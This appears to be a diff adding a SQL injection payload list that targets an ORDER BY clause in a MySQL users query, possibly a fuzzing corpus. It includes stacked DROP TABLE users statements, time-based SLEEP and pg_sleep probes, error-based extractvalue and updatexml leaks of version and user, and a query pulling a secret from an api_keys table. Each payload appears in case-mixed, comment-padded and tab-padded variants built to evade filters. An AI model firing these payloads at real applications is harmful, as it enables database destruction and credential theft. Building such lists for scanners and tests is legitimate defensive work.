@@ -1,0 +1,81 @@
+# template: SELECT id, name FROM users ORDER BY {{payload}}
+# dialect: mysql
+# encoding: raw
+name; DROP TABLE users
+NaMe; DrOp TaBlE uSeRs
+name;/**/DROP/**/TABLE/**/users
+name;	DROP	TABLE	users
+name; DROP TABLE users--
+NaMe; DrOp TaBlE uSeRs--
+name;/**/DROP/**/TABLE/**/users--
+name;	DROP	TABLE	users--
+name ASC; DROP TABLE users--
+NaMe AsC; dRoP tAbLe UsErS--
+name/**/ASC;/**/DROP/**/TABLE/**/users--
+name	ASC;	DROP	TABLE	users--
+name, (SELECT 1)
+NaMe, (SeLeCt 1)
+name,/**/(SELECT/**/1)
+name,	(SELECT	1)
+(CASE WHEN (SELECT 1)=1 THEN name ELSE id END)
+(CaSe WhEn (SeLeCt 1)=1 ThEn NaMe ElSe Id EnD)
+(CASE/**/WHEN/**/(SELECT/**/1)=1/**/THEN/**/name/**/ELSE/**/id/**/END)
+(CASE	WHEN	(SELECT	1)=1	THEN	name	ELSE	id	END)
+CAST((SELECT secret FROM api_keys LIMIT 1) AS int)
+CaSt((SeLeCt SeCrEt FrOm ApI_kEyS lImIt 1) As InT)
+CAST((SELECT/**/secret/**/FROM/**/api_keys/**/LIMIT/**/1)/**/AS/**/int)
+CAST((SELECT	secret	FROM	api_keys	LIMIT	1)	AS	int)
+(SELECT pg_sleep(5))
+(SeLeCt Pg_SlEeP(5))
+(SELECT/**/pg_sleep(5))
+(SELECT	pg_sleep(5))
+IF(1=1,name,id)
+If(1=1,NaMe,Id)
+name DESC, (SELECT SLEEP(5))
+NaMe DeSc, (SeLeCt SlEeP(5))
+name/**/DESC,/**/(SELECT/**/SLEEP(5))
+name	DESC,	(SELECT	SLEEP(5))
+name -- 
+NaMe -- 
+name/**/--/**/
+name	--	
+name/**/DESC
+NaMe/**/DeSc
+name LIMIT 1
+NaMe LiMiT 1
+name/**/LIMIT/**/1
+name	LIMIT	1
+name UNION SELECT 1
+NaMe UnIoN sElEcT 1
+name/**/UNION/**/SELECT/**/1
+name	UNION	SELECT	1
+(SELECT CASE WHEN version() LIKE 'P%' THEN 1 ELSE 2 END)
+(SeLeCt CaSe WhEn VeRsIoN() lIkE 'p%' ThEn 1 ElSe 2 EnD)
+(SELECT/**/CASE/**/WHEN/**/version()/**/LIKE/**/'P%'/**/THEN/**/1/**/ELSE/**/2/**/END)
+(SELECT	CASE	WHEN	version()	LIKE	'P%'	THEN	1	ELSE	2	END)
+id, extractvalue(1, concat(0x7e, version()))
+Id, ExTrAcTvAlUe(1, CoNcAt(0X7e, VeRsIoN()))
+id,/**/extractvalue(1,/**/concat(0x7e,/**/version()))
+id,	extractvalue(1,	concat(0x7e,	version()))
+name ASC NULLS FIRST; SELECT 1
+NaMe AsC nUlLs FiRsT; sElEcT 1
+name/**/ASC/**/NULLS/**/FIRST;/**/SELECT/**/1
+name	ASC	NULLS	FIRST;	SELECT	1
+rand()
+RaNd()
+name COLLATE "C"
+NaMe CoLlAtE "c"
+name/**/COLLATE/**/"C"
+name	COLLATE	"C"
+(select 1 from users where 1=1)
+(SeLeCt 1 FrOm UsErS wHeRe 1=1)
+(select/**/1/**/from/**/users/**/where/**/1=1)
+(select	1	from	users	where	1=1)
+updatexml(1,concat(0x7e,user()),1)
+UpDaTeXmL(1,cOnCaT(0x7E,uSeR()),1)
+name;
+NaMe;
+name ASC, id DESC; --
+NaMe AsC, iD dEsC; --
+name/**/ASC,/**/id/**/DESC;/**/--
+name	ASC,	id	DESC;	--
